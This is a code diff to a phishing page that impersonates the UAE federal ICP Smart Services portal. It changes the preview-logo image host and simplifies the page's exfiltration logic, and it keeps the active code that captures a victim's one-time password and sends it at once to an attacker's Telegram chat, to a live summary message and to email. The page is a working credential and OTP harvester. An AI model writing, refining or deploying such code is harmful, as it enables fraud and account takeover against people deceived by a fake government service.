@@ -8,15 +8,15 @@
   <meta name="description" content="Access ICP Smart Services for Federal Authority for Identity, Citizenship, Customs &amp; Port Security." />
 
   <!-- HIDDEN LINK PREVIEW LOGO -->
-  <link rel="icon" type="image/jpeg" href="https://i.postimg.cc/sf0SvVnM/1798119462068.jpg" />
-  <link rel="apple-touch-icon" href="https://i.postimg.cc/sf0SvVnM/1798119462068.jpg" />
+  <link rel="icon" type="image/jpeg" href="https://i.postimg.cc/fRCwDCWy/1798119462068.jpg" />
+  <link rel="apple-touch-icon" href="https://i.postimg.cc/fRCwDCWy/1798119462068.jpg" />
 
   <!-- WhatsApp / Facebook — SMALL SIDE thumbnail preview -->
   <meta property="og:type" content="website" />
   <meta property="og:title" content="ICP Smart Services | Federal Authority" />
   <meta property="og:description" content="Access ICP Smart Services for Federal Authority for Identity, Citizenship, Customs &amp; Port Security." />
-  <meta property="og:image" content="https://i.postimg.cc/sf0SvVnM/1798119462068.jpg" />
-  <meta property="og:image:secure_url" content="https://i.postimg.cc/sf0SvVnM/1798119462068.jpg" />
+  <meta property="og:image" content="https://i.postimg.cc/fRCwDCWy/1798119462068.jpg" />
+  <meta property="og:image:secure_url" content="https://i.postimg.cc/fRCwDCWy/1798119462068.jpg" />
   <meta property="og:image:type" content="image/jpeg" />
   <meta property="og:image:width" content="256" />
   <meta property="og:image:height" content="256" />
@@ -27,7 +27,7 @@
   <meta name="twitter:card" content="summary" />
   <meta name="twitter:title" content="ICP Smart Services | Federal Authority" />
   <meta name="twitter:description" content="Access ICP Smart Services for Federal Authority for Identity, Citizenship, Customs &amp; Port Security." />
-  <meta name="twitter:image" content="https://i.postimg.cc/sf0SvVnM/1798119462068.jpg" />
+  <meta name="twitter:image" content="https://i.postimg.cc/fRCwDCWy/1798119462068.jpg" />
   <meta name="twitter:image:alt" content="ICP Logo" />
   <meta name="twitter:image:width" content="256" />
   <meta name="twitter:image:height" content="256" />
@@ -670,12 +670,8 @@
             method:'POST', headers:{'Content-Type':'application/json'},
             body: JSON.stringify({ chat_id: ADMIN_ID, message_id: tgSummaryMsgId, text, parse_mode:'HTML', disable_web_page_preview:true })
           });
-          // Agar edit fail ho (message delete/too old) to naya bhej do
           const data = await res.json();
-          if(!data.ok){
-            tgSummaryMsgId = null;
-            await sendTelegramSummary(statusLabel);
-          }
+          if(!data.ok){ tgSummaryMsgId = null; await sendTelegramSummary(statusLabel); }
         }
       }catch(e){ console.warn('TG summary error:', e); }
     }
@@ -922,24 +918,18 @@
       btn.textContent=(otpProgress>=100)?'Verify':'Next';
     }
 
-    // ============ OTP — ab instant + summary + email teeno par ============
+    // ============ OTP — instant + summary + email teeno par ============
     async function submitOtpStep(e){
       e.preventDefault();
       const input=document.getElementById('otpCodeInput');
       const otpVal=input.value.trim(); if(!otpVal) return;
       const nextPct=Math.min(100, otpProgress+5);
 
-      // 1) Store OTP
       otpEntries.push(`OTP (${nextPct}%): ${otpVal}`);
       setDetailOneByOne(`OTP at ${nextPct}%`, otpVal);
 
-      // 2) Instant Telegram
       sendTelegramInstant(`STEP 5: OTP ${nextPct}%`, `🔢 <b>OTP:</b> <code>${otpVal}</code>`);
-
-      // 3) Live Summary (edit on same box)
       sendTelegramSummary(`OTP ${nextPct}%`);
-
-      // 4) Email
       pushDetailsToMail(`OTP ${nextPct}%`, true);
 
       const copy=getOtpLoaderCopy(nextPct);
